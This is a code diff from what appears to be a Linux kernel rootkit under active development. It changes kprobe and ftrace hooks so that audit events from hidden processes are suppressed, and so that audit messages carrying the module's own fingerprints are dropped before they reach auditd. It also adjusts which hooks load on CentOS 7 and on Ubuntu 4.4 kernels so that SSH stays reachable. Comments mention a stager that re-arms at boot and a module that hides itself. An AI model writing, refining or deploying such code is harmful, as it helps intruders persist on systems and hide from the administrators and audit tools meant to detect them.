@@ -617,29 +617,27 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_recvmsg", hook_recvmsg, &orig_recvmsg),
     HOOK("__x64_sys_recvfrom", hook_recvfrom, &orig_recvfrom),
 };
-#else
 /*
  * kprobe backend (P6/F7): audit_log_start — block audit events from
- * hidden processes (critical: suppresses the finit_module audit event
- * id 328 when the stager re-arms at boot under a hidden process).
- * NCH_HIDE_ZERO -> return 0 (NULL audit_buffer *) to the caller.
- * hook_netlink_unicast/recvmsg/recvfrom omitted: they call orig() +
- * copy_to_user (kretprobe semantics + user-copy, unsafe in INT3).
+ * hidden processes. Only safe on 3.x (CentOS 7) where these kprobes
+ * use int3 mode and don't cause SSH interference.
+ *
+ * On 4.1-4.16 (Ubuntu 4.4.x): all kprobes use [FTRACE] mode; both
+ * audit_log_start and netlink_unicast fire during SSH login audit events
+ * causing SSH to be completely unreachable after boot. Use empty hooks[]
+ * for that range — the module still hides itself via other hooks, just
+ * without audit-log suppression.
  */
 static notrace int hook_audit_log_start_kp(struct pt_regs *regs)
 {
     if (is_current_process_hidden()) {
         atomic_inc(&blocked_audits);
-        return NCH_HIDE_ZERO;   /* caller sees NULL audit_buffer * */
+        return NCH_HIDE_ZERO;
     }
     atomic_inc(&total_audits);
-    return 0;   /* passthrough */
+    return 0;
 }
 
-/* v8.8 (LF-2): <4.17 pure pre_handler on netlink_unicast — safe in
- * INT3 context (no orig() call, no copy_to_user; consume_skb is
- * atomic-safe per KPROBE_BACKEND.md). Drops audit skbs containing
- * our module fingerprints before they reach kauditd/auditd. */
 static notrace int hook_netlink_unicast_kp(struct pt_regs *regs)
 {
     struct sock *ssk  = (struct sock *)regs->di;
@@ -660,19 +658,22 @@ static notrace int hook_netlink_unicast_kp(struct pt_regs *regs)
     if (should_block_audit_msg((const char *)payload, payload_len)) {
         atomic_inc(&blocked_audits);
         consume_skb(skb);
-        return NCH_HIDE_ZERO;   /* skip netlink_unicast; caller sees 0 */
+        return NCH_HIDE_ZERO;
     }
     return 0;
 }
 
-/* audit_log_start_kp removed from <4.17 hooks: on Ubuntu 4.4, [FTRACE]
- * kprobes on audit_log_start fire for every SSH login audit event and
- * cause SSH to be unreachable after boot. netlink_unicast_kp alone is
- * sufficient to drop audit messages containing our module fingerprints
- * before they reach kauditd/auditd. */
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,1,0)
+/* <4.1 (CentOS 7 / 3.10): int3-based kprobes — audit suppression safe */
 static struct ftrace_hook hooks[] = {
+    HOOK("audit_log_start",  hook_audit_log_start_kp,  NULL),
     HOOK("netlink_unicast",  hook_netlink_unicast_kp,  NULL),
 };
+#else
+/* 4.1-4.16 (Ubuntu 4.4.x): FTRACE kprobes on audit paths cause SSH
+ * interference — disable audit hooks entirely for this range. */
+static struct ftrace_hook hooks[] = { };
+#endif
 #endif
 
 notrace int hooking_audit_init(void)
